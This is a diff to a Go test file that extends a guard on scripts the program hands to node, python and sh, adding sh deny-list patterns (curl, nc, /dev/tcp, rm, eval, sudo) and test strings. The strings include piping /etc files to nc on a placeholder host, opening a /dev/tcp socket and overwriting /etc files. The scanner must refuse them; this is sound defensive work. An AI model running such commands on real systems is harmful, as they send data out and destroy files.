@@ -12,16 +12,18 @@ import (
 
 // THE SCRIPTS THIS PROGRAM HANDS TO ANOTHER (2026-11-11, beside
 // notelemetry_test.go). L5 asks node and python what they trust by running a
-// script of ours in them - node -e and python -I -S -B -c, ADR111 and ADR112.
+// script of ours in them - node -e and python -I -S -B -c, ADR111 and ADR112 -
+// and reads the store of a WSL distribution through one of sh, ADR179.
 // The script is a constant in our source, and every guard in Go reads it as a
 // string: a line of it that fetched a page would open a connection from a
 // process this program started, past every import guard and every allowlist,
 // in a language none of them reads.
 //
 // So every script handed to an interpreter is registered here, and its text is
-// held to a list of what may not be in it: the modules and calls of those two
+// held to a list of what may not be in it: the modules and calls of those
 // languages that open a connection or start a program, and the ones that run
-// code nobody can read - eval, exec, a computed import. A string that looks
+// code nobody can read - eval, exec, a computed import. A script of sh may not
+// write either, because it runs on a system of somebody's own. A string that looks
 // like a script and is not registered is reported, so a new one cannot arrive
 // unread.
 //
@@ -37,19 +39,25 @@ type scriptLanguage string
 const (
 	nodeScript   scriptLanguage = "node"
 	pythonScript scriptLanguage = "python"
+	shellScript  scriptLanguage = "sh"
 )
 
 // childScripts are the constants handed to an interpreter, as file|constant.
 var childScripts = map[string]scriptLanguage{
 	"internal/adapter/probe/node/answer.go|script":   nodeScript,
 	"internal/adapter/probe/python/answer.go|script": pythonScript,
+
+	"internal/adapter/probe/systemstore/wslfiles.go|readBundle":      shellScript,
+	"internal/adapter/probe/systemstore/wslfiles.go|readDirectories": shellScript,
 }
 
 // looksLikeScript are the marks of a script in a string: a require of a module
-// in node, and an import statement on a line of its own in python.
+// in node, an import statement on a line of its own in python, and a loop or a
+// condition in sh.
 var looksLikeScript = map[scriptLanguage]*regexp.Regexp{
 	nodeScript:   regexp.MustCompile(`require\s*\(\s*['"]`),
 	pythonScript: regexp.MustCompile(`(?m)^\s*(import\s+[A-Za-z_][\w.]*(\s*,\s*[\w.]+)*\s*$|from\s+[\w.]+\s+import\s+\w)`),
+	shellScript:  regexp.MustCompile(`;\s*(do|then)\b`),
 }
 
 // refusedInScript are what a script may not hold, by language, each with why.
@@ -72,6 +80,15 @@ var refusedInScript = map[scriptLanguage][]struct {
 		{regexp.MustCompile(`\.(connect|request)\s*\(`), "a connection or a request of its own"},
 		{regexp.MustCompile(`\b(eval|exec|compile|__import__)\s*\(|\bimportlib\b`), "code nobody can read - built from a string or imported by a computed name"},
 		{regexp.MustCompile(`\bos\.(system|popen|exec\w*|spawn\w*|fork\w*|startfile)\b`), "another program started"},
+	},
+	shellScript: {
+		{regexp.MustCompile(`>`), "a file written"},
+		{regexp.MustCompile(`\b(tee|rm|rmdir|mv|cp|ln|dd|touch|mkdir|mktemp|install|truncate|chmod|chown|sed\s+-i|update-ca-\w+)\b`),
+			"a command that changes files"},
+		{regexp.MustCompile(`\b(curl|wget|nc|ncat|ssh|scp|rsync|openssl|telnet|ping|nslookup|dig|getent|apt|dnf|pacman|zypper|apk)\b|/dev/(tcp|udp)`),
+			"a program that opens a connection"},
+		{regexp.MustCompile("\\b(eval|exec|source|sudo|su|sh|bash|python3?|perl|awk|xargs)\\b|(^|[;&|]\\s*|\\n\\s*)\\.\\s|`"),
+			"code nobody can read, or another program started"},
 	},
 }
 
@@ -158,7 +175,7 @@ func checkChildScripts(files []sourceFile) []Violation {
 		registered, unregistered := scriptsIn(sf)
 		for _, lit := range unregistered {
 			violations = append(violations, Violation{sf.rel, sf.fset.Position(lit.Pos()).Line, fmt.Sprintf(
-				"%s holds a string that reads like a script for node or python and is not on childScripts in "+
+				"%s holds a string that reads like a script for node, python or sh and is not on childScripts in "+
 					"childscripts_test.go - a script handed to another program runs past every guard in Go, so "+
 					"each one is registered and read", sf.rel)})
 		}
@@ -222,13 +239,25 @@ func TestTheScriptScanReadsWhatItMustRead(t *testing.T) {
 		{pythonScript, "exec(code)", true},
 		{pythonScript, "c.connect(('x', 443))", true},
 		{pythonScript, "import base64, json, os, ssl, sys\nfrom pip._vendor import urllib3\nfrom pip._vendor.urllib3.util.ssl_ import create_urllib3_context\nx = sys.executable\ny = getattr(urllib3, '__version__', None)", false},
+		{shellScript, "for f in /etc/*; do cat \"$f\" > /tmp/x; done", true},
+		{shellScript, "for f in /etc/*; do cat \"$f\" | tee -a /etc/x; done", true},
+		{shellScript, "if [ -e /etc/x ]; then rm /etc/x; fi", true},
+		{shellScript, "update-ca-trust", true},
+		{shellScript, "if [ -e /x ]; then curl https://x; fi", true},
+		{shellScript, "cat /etc/x | nc x 443", true},
+		{shellScript, "exec 3<>/dev/tcp/x/443", true},
+		{shellScript, "eval \"$1\"", true},
+		{shellScript, "cat x\n. /etc/profile", true},
+		{shellScript, "x=`id`", true},
+		{shellScript, "for f in \"$d\"/* \"$d\"/.[!.]*; do\n  if [ -r \"$f\" ]; then printf '= %s\\n' \"$(wc -c < \"$f\" | tr -d ' ')\"; cat \"$f\"; fi\ndone", false},
 	} {
 		if got := scriptProblems(c.language, c.text); (len(got) > 0) != c.refused {
 			t.Errorf("%s script %q: refused %v, and had to be %v (%v)", c.language, c.text, len(got) > 0, c.refused, got)
 		}
 	}
-	unregistered := sourceFrom(t, "internal/adapter/probe/planted.go", "package p\n\nconst s = `import socket`\n\nvar t = \"require('x')\"\n")
-	if got := checkChildScripts([]sourceFile{unregistered}); len(got) != 2 {
-		t.Errorf("two unregistered scripts gave %d violation(s): %v", len(got), got)
+	unregistered := sourceFrom(t, "internal/adapter/probe/planted.go", "package p\n\nconst s = `import socket`\n\nvar t = \"require('x')\"\n\n"+
+		"var u = \"if [ -e /x ]; then id; fi\"\n")
+	if got := checkChildScripts([]sourceFile{unregistered}); len(got) != 3 {
+		t.Errorf("three unregistered scripts gave %d violation(s): %v", len(got), got)
 	}
 }
